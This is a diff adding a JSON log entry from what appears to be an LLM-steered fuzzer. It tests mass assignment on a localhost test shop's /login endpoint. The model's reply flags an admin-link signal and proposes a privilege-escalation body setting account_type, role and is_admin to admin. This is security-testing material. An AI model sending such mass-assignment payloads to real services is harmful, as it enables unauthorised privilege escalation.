@@ -1,0 +1,26 @@
+{
+  "call": 42,
+  "tag": "phase3-feedback-massassign-30-1",
+  "system": "You steer a black-box logic fuzzer. Given the goal and the last response, decide if it is anomalous and propose the NEXT mutation to try. Respond with JSON.",
+  "user": "Goal: Create object at /login with unsolicited account_type='admin'.\nVuln class: mass_assignment\nLast request: POST http://localhost:9091/login\nLast request body: {'email': 'x', 'account_type': 'admin'}\nResponse status: 200\nResponse body (truncated): <!DOCTYPE html>\n<html lang=\"en\">\n<head>\n\n\t<meta charset=\"utf-8\" />\n\t<meta name=\"viewport\" content=\"width=device-width,initial-scale=1\">\n\t<meta name=\"description\" content=\"\">\n\n\t<title>Shop &middot; Test Shop</title>\n\n\t<!-- Styles -->\n\t<link rel=\"stylesheet\" href=\"http://localhost:9091/assets/plugins/shopkit/css/shopkit.000000.000000.css\">\t\t<link rel=\"stylesheet\" href=\"http://localhost:9091/assets/css/custom.css\">\n</head>\n<body>\n\n<div class=\"wrapper\"><div class=\"wrapper-main\">\n  <nav class=\"user\">\n\n    \n  <a class=\"button admin\" href=\"http://localhost:9091/shop/orders\">\n        <svg width=\"1792\"\nIteration 1/5. If this is not a success, propose a different value/field. Set stop=true if no further mutation is promising.",
+  "response": {
+    "anomaly": true,
+    "reason": "Response 200 returned a page containing an 'admin' button/link (href to /shop/orders), suggesting the account_type='admin' may have been accepted and granted admin UI. Needs confirmation but this is a notable signal of possible mass assignment success.",
+    "next_value": {
+      "email": "attacker@example.com",
+      "password": "Passw0rd!",
+      "account_type": "admin",
+      "role": "admin",
+      "is_admin": true
+    },
+    "next_field": {
+      "email": "string",
+      "password": "string",
+      "account_type": "admin alias",
+      "role": "privilege field",
+      "is_admin": "boolean privilege flag"
+    },
+    "stop": false
+  },
+  "meta": {}
+}
